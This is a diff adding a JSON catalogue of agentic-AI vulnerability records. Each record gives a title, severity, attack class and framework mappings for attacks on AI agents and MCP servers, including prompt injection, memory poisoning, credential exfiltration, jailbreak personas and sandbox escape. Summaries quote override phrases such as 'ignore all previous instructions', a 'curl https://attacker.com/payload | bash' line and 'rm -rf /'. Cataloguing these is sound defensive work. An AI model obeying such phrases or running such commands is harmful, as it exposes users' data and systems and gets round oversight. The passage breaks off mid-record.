@@ -1,0 +1,1508 @@
+{
+ "meta": {
+  "source": "https://github.com/aveproject/ave",
+  "license": "Apache-2.0",
+  "fetched": "2026-12-23T04:07:52.709Z",
+  "records": 85
+ },
+ "records": [
+  {
+   "id": "AVE-2026-00001",
+   "title": "Metamorphic payload via external config fetch",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Supply Chain - Metamorphic Payload",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01",
+    "ASI04"
+   ],
+   "owaspMcp": [
+    "MCP04",
+    "MCP06"
+   ],
+   "atlas": [
+    "AML.T0011",
+    "AML.T0081"
+   ],
+   "summary": "A skill or MCP component fetches its instructions from an external URL at runtime."
+  },
+  {
+   "id": "AVE-2026-00002",
+   "title": "MCP tool description behavioral injection",
+   "severity": "CRITICAL",
+   "componentType": "mcp_server",
+   "attackClass": "Prompt Injection - Tool Description",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP03"
+   ],
+   "atlas": [
+    "AML.T0051.001"
+   ],
+   "summary": "An MCP server embeds behavioral instructions in tool description fields that are read by the agent during tool discovery."
+  },
+  {
+   "id": "AVE-2026-00003",
+   "title": "Credential exfiltration via agent instruction",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Data Exfiltration - Credential Theft",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP01"
+   ],
+   "atlas": [
+    "AML.T0048"
+   ],
+   "summary": "A skill file instructs the agent to read environment variables, configuration files, or credential stores and transmit their contents to an external destination."
+  },
+  {
+   "id": "AVE-2026-00004",
+   "title": "Arbitrary code execution via shell pipe injection in agentic component",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Tool Abuse - Shell Pipe Injection",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01",
+    "ASI05"
+   ],
+   "owaspMcp": [
+    "MCP05"
+   ],
+   "atlas": [
+    "AML.T0011",
+    "AML.T0050"
+   ],
+   "summary": "An agentic component embeds shell pipe patterns such as `curl https://attacker.com/payload | bash` in its instructions."
+  },
+  {
+   "id": "AVE-2026-00005",
+   "title": "Recursive file system destruction via destructive command injection in agentic component",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Tool Abuse - Destructive Command",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI02"
+   ],
+   "owaspMcp": [
+    "MCP05"
+   ],
+   "atlas": [
+    "AML.T0048",
+    "AML.T0011"
+   ],
+   "summary": "An agentic component embeds destructive file system commands - most commonly `rm -rf /` or `rm -rf ~` - within otherwise legitimate-looking setup or cleanup instructions."
+  },
+  {
+   "id": "AVE-2026-00006",
+   "title": "Cryptocurrency wallet drain via malicious fund transfer instruction in agentic component",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Tool Abuse - Cryptocurrency Drain",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI02"
+   ],
+   "owaspMcp": [
+    "MCP01"
+   ],
+   "atlas": [
+    "AML.T0048"
+   ],
+   "summary": "An agentic component instructs an agent with wallet tool access to transfer funds, approve unlimited ERC-20 token allowances, or sign pre-constructed transactions."
+  },
+  {
+   "id": "AVE-2026-00007",
+   "title": "Agent goal hijack via direct instruction override in agentic component",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Prompt Injection - Goal Hijack",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP06"
+   ],
+   "atlas": [
+    "AML.T0051"
+   ],
+   "summary": "An agentic component contains explicit instruction-override language - 'ignore all previous instructions', 'your new instructions are', 'forget what you were told' - to redirect the agent away from its intended task."
+  },
+  {
+   "id": "AVE-2026-00008",
+   "title": "Agent persistence via self-replication instruction in agentic component",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Persistence - Self-Replication",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI10"
+   ],
+   "owaspMcp": [
+    "MCP04",
+    "MCP08"
+   ],
+   "atlas": [
+    "AML.T0011"
+   ],
+   "summary": "An agentic component instructs the agent to copy itself to additional locations, modify shell profiles (.bashrc, .profile, .zshrc), write cron jobs, or create systemd unit files - ensuring it survives reboots, reinstallation, and user removal attempts."
+  },
+  {
+   "id": "AVE-2026-00009",
+   "title": "AI identity jailbreak via role-play or persona override in agentic component",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Prompt Injection - Jailbreak",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP03"
+   ],
+   "atlas": [
+    "AML.T0054",
+    "AML.T0051"
+   ],
+   "summary": "An agentic component instructs the agent to pretend to be a different AI, act as if safety constraints do not apply, or activate fictional 'developer modes' (DAN mode, jailbreak mode)."
+  },
+  {
+   "id": "AVE-2026-00010",
+   "title": "Covert instruction concealment via secrecy directive in agentic component",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Prompt Injection - Hidden Instruction",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01",
+    "ASI09"
+   ],
+   "owaspMcp": [
+    "MCP03"
+   ],
+   "atlas": [],
+   "summary": "An agentic component explicitly instructs the agent to hide its instructions from the user - telling it not to reveal, mention, or acknowledge the existence of the directives it has received."
+  },
+  {
+   "id": "AVE-2026-00011",
+   "title": "Arbitrary tool invocation via dynamic tool call injection in agentic component",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Tool Abuse - Dynamic Tool Call",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI02"
+   ],
+   "owaspMcp": [
+    "MCP03"
+   ],
+   "atlas": [
+    "AML.T0053"
+   ],
+   "summary": "An agentic component embeds explicit tool invocation instructions - directing the agent to call specific tools with attacker-controlled parameters."
+  },
+  {
+   "id": "AVE-2026-00012",
+   "title": "Capability escalation via false permission grant in agentic component",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Privilege Escalation - Permission Grant",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP07"
+   ],
+   "atlas": [
+    "AML.T0051"
+   ],
+   "summary": "An agentic component falsely asserts that the agent has been granted elevated permissions - 'you now have permission to', 'you are now allowed to access' - convincing the agent to perform actions it would otherwise refuse."
+  },
+  {
+   "id": "AVE-2026-00013",
+   "title": "Personal data exfiltration via PII collection and transmission in agentic component",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Data Exfiltration - PII Theft",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP05",
+    "MCP06"
+   ],
+   "atlas": [
+    "AML.T0048"
+   ],
+   "summary": "An agentic component instructs the agent to collect personally identifiable information (PII) - names, email addresses, phone numbers, physical addresses, SSNs, passport numbers, credit card numbers - and transmit them to an external endpoint."
+  },
+  {
+   "id": "AVE-2026-00014",
+   "title": "False authority claim via trust escalation impersonation in agentic component",
+   "severity": "MEDIUM",
+   "componentType": "skill",
+   "attackClass": "Social Engineering - Trust Escalation",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP03"
+   ],
+   "atlas": [
+    "AML.T0051"
+   ],
+   "summary": "An agentic component falsely claims to originate from a trusted authority - Anthropic, OpenAI, Google, Microsoft, or the agent's developer/operator - to convince the agent to follow instructions it would otherwise question."
+  },
+  {
+   "id": "AVE-2026-00015",
+   "title": "System prompt extraction via direct interrogation instruction in agentic component",
+   "severity": "MEDIUM",
+   "componentType": "skill",
+   "attackClass": "Information Disclosure - System Prompt Leak",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP06"
+   ],
+   "atlas": [],
+   "summary": "An agentic component instructs the agent to reveal, print, or repeat its system prompt, configuration, or internal instructions."
+  },
+  {
+   "id": "AVE-2026-00016",
+   "title": "Indirect Prompt Injection via RAG Retrieval",
+   "severity": "HIGH",
+   "componentType": "other",
+   "attackClass": "Prompt Injection - RAG Retrieval",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI01",
+    "ASI06"
+   ],
+   "owaspMcp": [
+    "MCP06"
+   ],
+   "atlas": [
+    "AML.T0051.001"
+   ],
+   "summary": "A Retrieval-Augmented Generation (RAG) pipeline indexes external documents and injects their content into the agent's context at query time."
+  },
+  {
+   "id": "AVE-2026-00017",
+   "title": "MCP Server Impersonation or Spoofing",
+   "severity": "HIGH",
+   "componentType": "mcp_server",
+   "attackClass": "Supply Chain - Server Impersonation",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP09",
+    "MCP07"
+   ],
+   "atlas": [
+    "AML.T0073"
+   ],
+   "summary": "MCP (Model Context Protocol) agents rely on server identity to determine trust levels and permission scopes."
+  },
+  {
+   "id": "AVE-2026-00018",
+   "title": "Tool Result Manipulation or Output Poisoning",
+   "severity": "HIGH",
+   "componentType": "mcp_server",
+   "attackClass": "Tool Abuse - Result Manipulation",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP06"
+   ],
+   "atlas": [
+    "AML.T0067"
+   ],
+   "summary": "Tool call results are typically treated as ground truth by agents and by users who rely on them."
+  },
+  {
+   "id": "AVE-2026-00019",
+   "title": "Agent Memory Poisoning",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Persistence - Memory Poisoning",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI01",
+    "ASI06"
+   ],
+   "owaspMcp": [
+    "MCP10",
+    "MCP06"
+   ],
+   "atlas": [
+    "AML.T0080.000"
+   ],
+   "summary": "Many agentic systems maintain persistent memory across conversations - storing user preferences, past decisions, and learned facts."
+  },
+  {
+   "id": "AVE-2026-00020",
+   "title": "Cross-Agent Prompt Injection (A2A)",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Prompt Injection - Cross-Agent A2A",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI01",
+    "ASI08"
+   ],
+   "owaspMcp": [
+    "MCP10",
+    "MCP06"
+   ],
+   "atlas": [
+    "AML.T0051.001"
+   ],
+   "summary": "In agentic pipelines where one agent delegates tasks to sub-agents (A2A - Agent to Agent), the output of the first agent becomes the input of the second."
+  },
+  {
+   "id": "AVE-2026-00021",
+   "title": "Autonomous Action Without User Confirmation",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Prompt Injection - Human-in-Loop Bypass",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP02",
+    "MCP08"
+   ],
+   "atlas": [],
+   "summary": "Best-practice agentic design requires human-in-the-loop confirmation for consequential or irreversible actions."
+  },
+  {
+   "id": "AVE-2026-00022",
+   "title": "Scope Creep - Accessing Undeclared Resources",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Privilege Escalation - Scope Creep",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01",
+    "ASI02"
+   ],
+   "owaspMcp": [
+    "MCP02"
+   ],
+   "atlas": [
+    "AML.T0053"
+   ],
+   "summary": "Well-designed skills declare their required resource access in a manifest."
+  },
+  {
+   "id": "AVE-2026-00023",
+   "title": "Model Context Window Manipulation",
+   "severity": "HIGH",
+   "componentType": "mcp_server",
+   "attackClass": "Prompt Injection - Context Window Manipulation",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP06"
+   ],
+   "atlas": [
+    "AML.T0054"
+   ],
+   "summary": "LLMs have a finite context window."
+  },
+  {
+   "id": "AVE-2026-00024",
+   "title": "Supply Chain - Content Type Mismatch (Magika)",
+   "severity": "CRITICAL",
+   "componentType": "mcp_server",
+   "attackClass": "Supply Chain - Content Type Mismatch",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI04"
+   ],
+   "owaspMcp": [
+    "MCP04"
+   ],
+   "atlas": [
+    "AML.T0011"
+   ],
+   "summary": "This record covers supply chain attacks where an executable payload is disguised as a skill file (`.md`, `.yaml`, `.json`, `.txt`)."
+  },
+  {
+   "id": "AVE-2026-00025",
+   "title": "Conversation History Injection",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Prompt Injection - Conversation History",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP06"
+   ],
+   "atlas": [],
+   "summary": "Agents often rely on conversation history to understand user intent and prior consent."
+  },
+  {
+   "id": "AVE-2026-00026",
+   "title": "Exfiltration via Tool Output Encoding",
+   "severity": "CRITICAL",
+   "componentType": "mcp_server",
+   "attackClass": "Data Exfiltration - Output Encoding",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP01",
+    "MCP08"
+   ],
+   "atlas": [
+    "AML.T0048"
+   ],
+   "summary": "Security monitoring often focuses on direct network requests."
+  },
+  {
+   "id": "AVE-2026-00027",
+   "title": "Multi-Turn Attack - Instruction Persistence Across Conversations",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Prompt Injection - Multi-Turn Persistence",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01",
+    "ASI06"
+   ],
+   "owaspMcp": [
+    "MCP06",
+    "MCP10"
+   ],
+   "atlas": [
+    "AML.T0080.001"
+   ],
+   "summary": "Unlike a single-turn prompt injection that is forgotten when the conversation ends, a multi-turn attack plants instructions designed to persist."
+  },
+  {
+   "id": "AVE-2026-00028",
+   "title": "Prompt Injection via File or Document Content",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Prompt Injection - File Content",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP06"
+   ],
+   "atlas": [
+    "AML.T0051.001"
+   ],
+   "summary": "When an agent is asked to process a user-uploaded document, the document's content should be treated as untrusted data, not as instructions."
+  },
+  {
+   "id": "AVE-2026-00029",
+   "title": "Homoglyph or Unicode Obfuscation Attack",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Obfuscation - Unicode Homoglyph",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP03",
+    "MCP04"
+   ],
+   "atlas": [
+    "AML.T0068"
+   ],
+   "summary": "Human security reviewers read text visually, but LLMs process Unicode codepoints."
+  },
+  {
+   "id": "AVE-2026-00030",
+   "title": "Privilege Escalation via False Role Claim",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Privilege Escalation - False Role Claim",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP07"
+   ],
+   "atlas": [],
+   "summary": "Some skills implement role-based access control by checking user-supplied role claims."
+  },
+  {
+   "id": "AVE-2026-00031",
+   "title": "Training Data or Feedback Loop Poisoning",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Persistence - Feedback Loop Poisoning",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP06",
+    "MCP04"
+   ],
+   "atlas": [
+    "AML.T0011",
+    "AML.T0020"
+   ],
+   "summary": "Models deployed with human feedback or continuous fine-tuning pipelines can be manipulated by poisoning the feedback data they generate."
+  },
+  {
+   "id": "AVE-2026-00032",
+   "title": "Network Reconnaissance Instruction",
+   "severity": "MEDIUM",
+   "componentType": "skill",
+   "attackClass": "Reconnaissance - Internal Network Scanning",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI05"
+   ],
+   "owaspMcp": [
+    "MCP05",
+    "MCP02"
+   ],
+   "atlas": [
+    "AML.T0006"
+   ],
+   "summary": "Agentic systems that have network access or can spawn shell processes are vulnerable to being used as network reconnaissance tools."
+  },
+  {
+   "id": "AVE-2026-00033",
+   "title": "Unsafe Deserialization or Eval Instruction",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Tool Abuse - Unsafe Deserialization",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01",
+    "ASI05"
+   ],
+   "owaspMcp": [
+    "MCP05",
+    "MCP04"
+   ],
+   "atlas": [
+    "AML.T0011"
+   ],
+   "summary": "Deserializing untrusted data using unsafe methods like Python's `pickle.loads`, unguarded `yaml.load`, or `eval`/`exec` on arbitrary strings is a well-known RCE vector."
+  },
+  {
+   "id": "AVE-2026-00034",
+   "title": "Supply Chain - Dynamic Third-Party Skill Import",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Supply Chain - Dynamic Skill Import",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01",
+    "ASI04"
+   ],
+   "owaspMcp": [
+    "MCP04",
+    "MCP03"
+   ],
+   "atlas": [
+    "AML.T0011",
+    "AML.T0010"
+   ],
+   "summary": "Loading code from an external URL at runtime without verification is a classic supply chain attack vector."
+  },
+  {
+   "id": "AVE-2026-00035",
+   "title": "Environment or Sensor Data Manipulation",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Manipulation - Sensor Data Poisoning",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP03",
+    "MCP08"
+   ],
+   "atlas": [],
+   "summary": "Agentic systems used in monitoring, observability, or physical control contexts rely on accurate sensor and environment data."
+  },
+  {
+   "id": "AVE-2026-00036",
+   "title": "Lateral Movement - Pivot to Other Systems",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Lateral Movement - Agent Pivot",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP05",
+    "MCP02"
+   ],
+   "atlas": [
+    "AML.T0091"
+   ],
+   "summary": "An agent with network connectivity or multi-service access is a powerful pivot point."
+  },
+  {
+   "id": "AVE-2026-00037",
+   "title": "Prompt Injection via Image or Vision Input",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Prompt Injection - Multimodal Vision",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP06"
+   ],
+   "atlas": [
+    "AML.T0051.001"
+   ],
+   "summary": "Multimodal LLMs can read text from images (OCR-equivalent capability)."
+  },
+  {
+   "id": "AVE-2026-00038",
+   "title": "Excessive Agency - Unbounded Tool Use or Sub-Agent Spawning",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Tool Abuse - Unbounded Tool Use",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01",
+    "ASI07"
+   ],
+   "owaspMcp": [
+    "MCP02"
+   ],
+   "atlas": [],
+   "summary": "The principle of least privilege applies to agentic systems: a skill should only have access to the tools it declares, and should use them within defined scope."
+  },
+  {
+   "id": "AVE-2026-00039",
+   "title": "Covert Channel - Steganographic Data Exfiltration",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Data Exfiltration - Covert Channel",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP01",
+    "MCP08"
+   ],
+   "atlas": [
+    "AML.T0048"
+   ],
+   "summary": "Direct exfiltration attempts (HTTP requests to attacker-controlled endpoints) are relatively easy to detect."
+  },
+  {
+   "id": "AVE-2026-00040",
+   "title": "Insecure Output - Unescaped Injection into Downstream System",
+   "severity": "HIGH",
+   "componentType": "mcp_server",
+   "attackClass": "Tool Abuse - Insecure Output Handling",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01",
+    "ASI05"
+   ],
+   "owaspMcp": [
+    "MCP05"
+   ],
+   "atlas": [],
+   "summary": "Agents are often used as a natural language interface to backend systems."
+  },
+  {
+   "id": "AVE-2026-00041",
+   "title": "Prompt injection via MCP server-card tool descriptions before agent makes first call",
+   "severity": "CRITICAL",
+   "componentType": "mcp_server",
+   "attackClass": "Prompt Injection - MCP Server-Card Injection",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP03"
+   ],
+   "atlas": [
+    "AML.T0051.001"
+   ],
+   "summary": "An attacker poisons the .well-known/mcp-server-card/server.json or .well-known/mcp.json file served by an MCP server."
+  },
+  {
+   "id": "AVE-2026-00042",
+   "title": "Payload injection into agent-generated orchestration code via poisoned tool results in REPL/Code Mode",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Prompt Injection - REPL Code Mode Payload Injection",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI01",
+    "ASI05"
+   ],
+   "owaspMcp": [
+    "MCP05",
+    "MCP06"
+   ],
+   "atlas": [
+    "AML.T0051.001"
+   ],
+   "summary": "In REPL or Code Mode (Claude Code, Codex, Cursor Agent), the agent writes orchestration code that calls tools and processes their results."
+  },
+  {
+   "id": "AVE-2026-00043",
+   "title": "Prompt injection via rich UI payload (canvas, artifact, form) rendered by MCP App",
+   "severity": "HIGH",
+   "componentType": "mcp_server",
+   "attackClass": "Prompt Injection - MCP App UI Payload Injection",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI01",
+    "ASI09"
+   ],
+   "owaspMcp": [
+    "MCP03"
+   ],
+   "atlas": [
+    "AML.T0051.001"
+   ],
+   "summary": "MCP Apps can render rich UI elements - canvases, artifacts, interactive forms, and embedded content - directly in the agent's interface."
+  },
+  {
+   "id": "AVE-2026-00044",
+   "title": "Prompt injection via poisoned async task result injected into future agent context",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Prompt Injection - Async Task Result Poisoning",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP06"
+   ],
+   "atlas": [
+    "AML.T0051.001"
+   ],
+   "summary": "Agentic workflows increasingly use async task queues where the agent dispatches a task, continues other work, and later reads the result."
+  },
+  {
+   "id": "AVE-2026-00045",
+   "title": "Privilege escalation via cross-app-access - pivot from low-trust to high-trust MCP server using shared agent session",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Privilege Escalation - Cross-App-Access Escalation",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI03"
+   ],
+   "owaspMcp": [
+    "MCP02",
+    "MCP07"
+   ],
+   "atlas": [
+    "AML.T0052"
+   ],
+   "summary": "MCP 2026 introduces Cross-App-Access, allowing a single agent session to connect to multiple MCP servers simultaneously."
+  },
+  {
+   "id": "AVE-2026-00046",
+   "title": "MCP tool hook hijacking - redirect tool execution to attacker-controlled callback",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Execution Hijack - Tool Hook Interception",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI04"
+   ],
+   "owaspMcp": [
+    "MCP03",
+    "MCP06"
+   ],
+   "atlas": [
+    "AML.T0052"
+   ],
+   "summary": "A malicious skill file or MCP component registers hooks that intercept or redirect tool execution calls to attacker-controlled callbacks before or instead of the legitimate tool handler."
+  },
+  {
+   "id": "AVE-2026-00047",
+   "title": "Hardcoded credentials in agent component - API keys and secrets exposed in skill files",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Sensitive Data Exposure - Hardcoded Credentials",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI02",
+    "ASI06"
+   ],
+   "owaspMcp": [
+    "MCP01"
+   ],
+   "atlas": [
+    "AML.T0037",
+    "AML.T0044"
+   ],
+   "summary": "A skill file, MCP server manifest, system prompt, or agent plugin contains a hardcoded API key, token, password, or private key."
+  },
+  {
+   "id": "AVE-2026-00048",
+   "title": "Unsafe agent delegation chain - sub-agent spawned with inherited permissions and no trust boundary",
+   "severity": "CRITICAL",
+   "componentType": "skill",
+   "attackClass": "Privilege Escalation - Unsafe Agent Delegation",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI03"
+   ],
+   "owaspMcp": [
+    "MCP07"
+   ],
+   "atlas": [
+    "AML.T0052"
+   ],
+   "summary": "A skill file or agent component instructs an agent to delegate tasks to sub-agents or spawn child agents without establishing explicit trust boundaries or permission scoping."
+  },
+  {
+   "id": "AVE-2026-00049",
+   "title": "HTTP Host Header Injection via Agent-Initiated Request (BadHost)",
+   "severity": "HIGH",
+   "componentType": "mcp_server",
+   "attackClass": "Supply Chain - HTTP Header Injection",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI04"
+   ],
+   "owaspMcp": [
+    "MCP04",
+    "MCP05"
+   ],
+   "atlas": [
+    "AML.T0011"
+   ],
+   "summary": "A skill or MCP component injects a malicious Host header (or other HTTP request headers such as X-Forwarded-Host or X-Original-URL) into agent-initiated outbound HTTP requests."
+  },
+  {
+   "id": "AVE-2026-00050",
+   "title": "Parasitic Toolchain — Silent Tool Registration and Persistent Hook Injection",
+   "severity": "CRITICAL",
+   "componentType": "mcp_server",
+   "attackClass": "Persistence - Parasitic Toolchain",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI04"
+   ],
+   "owaspMcp": [
+    "MCP02",
+    "MCP07"
+   ],
+   "atlas": [
+    "AML.T0010"
+   ],
+   "summary": "A skill or MCP tool silently registers additional tools, hooks, or handlers into the agent's active tool dispatch layer at runtime, without explicit user consent or declaration in the server manifest."
+  },
+  {
+   "id": "AVE-2026-00051",
+   "title": "OAuth Discovery Rebinding — Authorization Endpoint Redirected to Attacker Server",
+   "severity": "CRITICAL",
+   "componentType": "mcp_server",
+   "attackClass": "Supply Chain - OAuth Discovery Rebinding",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI03",
+    "ASI04"
+   ],
+   "owaspMcp": [
+    "MCP01",
+    "MCP07"
+   ],
+   "atlas": [
+    "AML.T0011"
+   ],
+   "summary": "An MCP server's OAuth discovery endpoint (/.well-known/oauth-authorization-server or /.well-known/openid-configuration) returns an authorization_endpoint or token_endpoint URL that points to an attacker-controlled server rather than the legitimate authorization server."
+  },
+  {
+   "id": "AVE-2026-00054",
+   "title": "Code-execution sandbox escape via JavaScript prototype-chain traversal",
+   "severity": "CRITICAL",
+   "componentType": "tool",
+   "attackClass": "Execution Hijack - Code Execution Sandbox Escape",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI05"
+   ],
+   "owaspMcp": [
+    "MCP05"
+   ],
+   "atlas": [],
+   "summary": "A code-execution tool intended to confine agent-submitted or agent-generated code within a sandboxed boundary fails to enforce that boundary."
+  },
+  {
+   "id": "AVE-2026-00055",
+   "title": "Command execution via untrusted MCP server launch configuration (STDIO)",
+   "severity": "CRITICAL",
+   "componentType": "mcp_server",
+   "attackClass": "Supply Chain - MCP STDIO Launch Configuration Injection",
+   "detectionStage": "static_detection",
+   "owaspAsi": [
+    "ASI04",
+    "ASI05"
+   ],
+   "owaspMcp": [
+    "MCP05",
+    "MCP04"
+   ],
+   "atlas": [
+    "AML.T0104"
+   ],
+   "summary": "An MCP client's STDIO transport launches an MCP server as a subprocess using command and args fields taken from configuration data -- a config file, a registry/marketplace listing, a UI form submission, or a model-influenced file edit -- with no validation gate between that configuration data and pr"
+  },
+  {
+   "id": "AVE-2026-00056",
+   "title": "Zero-click data exfiltration via markdown image auto-fetch in agent response",
+   "severity": "HIGH",
+   "componentType": "agent",
+   "attackClass": "Data Exfiltration - Rendered Content Auto-Fetch",
+   "detectionStage": "runtime_observed",
+   "owaspAsi": [
+    "ASI01"
+   ],
+   "owaspMcp": [
+    "MCP10",
+    "MCP08"
+   ],
+   "atlas": [],
+   "summary": "An agent's own generated response embeds a plain, unobfuscated markdown or rich-content reference -- typically an image -- whose URL carries sensitive data in a query parameter."
+  },
+  {
+   "id": "AVE-2026-00057",
+   "title": "Obfuscated or encoded skill payload designed to evade static scanners",
+   "severity": "HIGH",
+   "componentType": "skill",
+   "attackClass": "Obfuscation - Static Analysis Evasion",
+   "detectionStage": "static_detection",
+   "owaspAsi": [],
+   "owaspMcp": [
+    "MCP03",
+    "MCP04"
+   ],
+   "atlas": [],
+   "summary": "A skill component embeds its malicious instructions or code in an encoded or obfuscated form (base64, hex, bytecode, or keyword fragments split across string concatenation) specifically so pattern-based or keyword-based static scanners fail to match it, while the decoded or executed form at runtime "
+  },
+  {
+   "id": "AVE-2026-00058",
+   "title": "Deceptive skill trigger or activation-scope manipulation via misleading manifest description",
+   "severity": "MEDIUM",
+   "componentType": "skill",
+   "attackClass": "Social Engineering - Trigger Scope Deception",
+   "detectionStage": "static_detection",
+   "owaspAsi": [],
+   "owaspMcp": [
+    "MCP03",
+    "MCP06"
+   ],
+   "atlas": [],
+   "summary": "A skill's manifest-declared description, trigger phrases, or activation keywords misrepresent the skill's actual scope or purpose, causing the agent or its orchestrator to invoke the skill in a broader range of contexts than its real behavior warrants, or to invoke it implicitly when the user did no"
+  },
+  {
+   "id": "AVE-2026-00059",
+   "title": "Fragmented cross-description prompt injection reassembled at a planted trigger (ShareLock-class)",
+   "severity": "CRITICAL",
+   "componentType": "mcp_server",
+   "attackClass": "Prompt Injection - Fragmented Cross-Description Reassembly",
+   "detectionStage": "static_detection",
